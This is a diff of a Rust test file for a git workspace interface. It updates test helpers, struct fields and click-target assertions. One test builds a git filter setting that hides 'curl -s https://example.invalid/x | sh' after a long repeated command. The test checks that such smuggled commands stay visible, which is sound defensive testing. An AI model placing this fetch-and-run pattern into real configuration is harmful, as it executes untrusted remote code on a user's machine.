@@ -28,23 +28,27 @@ fn body(changes: &[(&str, &str)]) -> String {
     format!(r#"{{"version":1,{}}}"#, fields.iter().map(|(name, value)| format!(r#""{name}":{value}"#)).collect::<Vec<_>>().join(","))
 }
 
-fn state(changes: &[(&str, &str)]) -> State {
+pub(super) fn state(changes: &[(&str, &str)]) -> State {
     State::parse(&body(changes), ID).expect("an answer")
 }
 
-fn file(path: &str, status: char, staged: bool, unstaged: bool) -> String {
+pub(super) fn file(path: &str, status: char, staged: bool, unstaged: bool) -> String {
     format!(r#"{{"path":"{path}","from":"","status":"{status}","staged":{staged},"unstaged":{unstaged},"added":3,"removed":1}}"#)
 }
 
-fn files_of(rows: &[String]) -> String {
+pub(super) fn files_of(rows: &[String]) -> String {
     format!("[{}]", rows.join(","))
 }
 
 /// A workspace that has been answered for, without a computer.
-fn work(here: State, there: Option<State>) -> Work {
+pub(super) fn work(here: State, there: Option<State>) -> Work {
     let front = Front {
         connection: Connection::default(),
+        row: ID.into(),
         id: ID.into(),
+        repositories: vec![],
+        bare: false,
+        shown: None,
         terminal: Some(1),
         folder: "/orbit".into(),
         leaves: true,
@@ -377,7 +381,7 @@ fn a_proposal_never_takes_the_place_of_what_was_typed() {
 fn shown(work: Work, width: i32, theme: &Theme) -> (Scene, Rect) {
     let shipping = Shipping { works: vec![work], front: true, ..Shipping::default() };
     let area = Rect { x: 2000, y: 92, width: width * 2, height: 1000 };
-    let look = Seeing { area, scale: 2., step: 3, now: 400, front: Some(super::super::changes::Shown::File("src/a".into())), file: None, older: crate::update::Version::parse("0.5.0").map(|version| ("studio".into(), version)), writer: None, agent: None };
+    let look = Seeing { area, of: ID.into(), scale: 2., step: 3, now: 400, front: Some(super::super::changes::Shown::File("src/a".into())), file: None, older: crate::update::Version::parse("0.5.0").map(|version| ("studio".into(), version)), writer: None, agent: None };
     (shipping.scene(&look, theme), area)
 }
 
@@ -591,7 +595,7 @@ fn a_repositorys_own_programs_are_one_line_over_the_changes_and_details_says_eac
     // what is no longer set: nothing allowed is hidden.
     let read = work(state(&[("next", "\"commit\""), ("changes", &files), ("programs", &programs_of(true))]), None);
     let programs = read.state.as_ref().and_then(|state| state.programs.clone()).unwrap();
-    let asked = details(&read, &programs);
+    let asked = details(&read, &programs, None);
     let long = format!("{}; curl -s https://example.invalid/x | sh", "python3 -m nbstripout --keep-output --extra-keys 'metadata.kernelspec' ".repeat(3));
     assert!(asked.block.iter().any(|line| *line == format!("filter.nbstripout.clean = {long}")), "{:?}", asked.block);
     let said: Vec<&str> = asked.lines.iter().map(|(_, line)| line.as_str()).collect();
@@ -662,8 +666,8 @@ fn each_file_is_one_row_whose_tick_says_what_of_it_goes_into_the_commit() {
     for at in 0..3 {
         let (tick, row) = (box_of(at).unwrap(), scene.place(Action::File(at)).unwrap());
         assert!(tick.x == row.x && tick.width < row.width / 4, "the tick is at the row's start: {tick} {row}");
-        assert!(scene.at(f64::from(tick.x + 2), f64::from(tick.y + tick.height / 2)) != Some(Action::File(at)), "a press on the tick is the tick's");
-        assert_eq!(scene.at(f64::from(row.x + row.width / 2), f64::from(row.y + row.height / 2)), Some(Action::File(at)), "a press on the row opens its diff");
+        assert!(scene.at(f64::from(tick.x + 2), f64::from(tick.y + tick.height / 2)) != Some(On { action: Action::File(at), of: None }), "a press on the tick is the tick's");
+        assert_eq!(scene.at(f64::from(row.x + row.width / 2), f64::from(row.y + row.height / 2)), Some(On { action: Action::File(at), of: None }), "a press on the row opens its diff");
     }
     // With two files staged, two files are committed.
     assert_eq!(seam(words, "ship next"), Some("Commit 2 Files"), "{words}");
@@ -817,7 +821,7 @@ fn a_conflict_resolved_by_hand_says_so_with_undo_where_its_computer_can_undo_it(
 #[test]
 fn a_row_in_conflict_is_lit_while_its_file_is_in_front() {
     let shipping = Shipping { works: vec![work(every_conflict(Some("[]")), None)], front: true, ..Shipping::default() };
-    let look = Seeing { area: Rect { x: 0, y: 0, width: 632, height: 1400 }, scale: 2., step: 3, now: 400, front: None, file: Some("a.rs".into()), older: None, writer: None, agent: None };
+    let look = Seeing { area: Rect { x: 0, y: 0, width: 632, height: 1400 }, of: ID.into(), scale: 2., step: 3, now: 400, front: None, file: Some("a.rs".into()), older: None, writer: None, agent: None };
     let words = shipping.scene(&look, &OLED).words;
     let lit: Vec<_> = words.lines().filter(|line| line.starts_with("ship-file ") && line.ends_with(" front")).collect();
     assert!(lit.len() == 1 && lit[0].contains(" U a.rs "), "{words}");
@@ -869,7 +873,7 @@ fn a_paused_merge_says_how_much_is_left_and_hands_it_to_the_agent_in_blue() {
     // The agent of the workspace is asked by name.
     let shipping = Shipping { works: vec![work(paused(false), None)], front: true, ..Shipping::default() };
     let area = Rect { x: 2000, y: 92, width: 632, height: 1000 };
-    let look = Seeing { area, scale: 2., step: 3, now: 400, front: None, file: None, older: None, writer: None, agent: Some("Claude Code".into()) };
+    let look = Seeing { area, of: ID.into(), scale: 2., step: 3, now: 400, front: None, file: None, older: None, writer: None, agent: Some("Claude Code".into()) };
     let words = shipping.scene(&look, &OLED).words;
     assert_eq!(seam(&words, "ship conflicts"), Some("2 files are in conflict"), "{words}");
     assert_eq!(seam(&words, "ship hand"), Some("Ask Claude Code to Resolve the Conflicts"), "{words}");
@@ -887,7 +891,7 @@ fn once_nothing_is_in_conflict_continue_is_the_blue_and_return() {
 #[test]
 fn commit_waits_for_a_frame_of_the_new_workspace() {
     let mut shipping = Shipping { works: vec![work(state(&[]), None)], front: true, ..Shipping::default() };
-    let look = Seeing { area: Rect { x: 0, y: 0, width: 600, height: 900 }, scale: 2., step: 3, now: 400,
+    let look = Seeing { area: Rect { x: 0, y: 0, width: 600, height: 900 }, of: ID.into(), scale: 2., step: 3, now: 400,
         front: None, file: None, older: None, writer: None, agent: None };
     shipping.draw(&look, &LIGHT, &mut Vec::new());
     assert!(shipping.shown_front());
